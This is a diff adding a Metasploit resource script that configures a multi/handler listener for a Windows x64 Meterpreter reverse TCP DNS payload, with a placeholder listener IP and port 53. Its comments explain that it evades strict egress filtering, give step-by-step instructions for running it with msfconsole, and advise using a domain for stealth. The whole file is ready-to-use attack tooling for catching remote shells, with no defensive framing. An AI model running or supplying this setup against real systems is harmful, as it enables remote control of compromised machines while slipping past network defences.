@@ -1,0 +1,14 @@
+# Windows x64 Meterpreter Reverse TCP DNS - DNS Tunneling
+# Good for environments with strict egress filtering (uses DNS queries)
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp_dns
+set LHOST YOUR_IP
+set LPORT 53
+set ExitOnSession false
+# run -j
+
+# INSTRUCTIONS:
+# 1. Replace YOUR_IP with your listener IP
+# 2. Ensure port 53 (DNS) is open or forwarded
+# 3. Run with: msfconsole -r this_file.rc
+# 4. For better stealth, use a domain instead of IP if possible
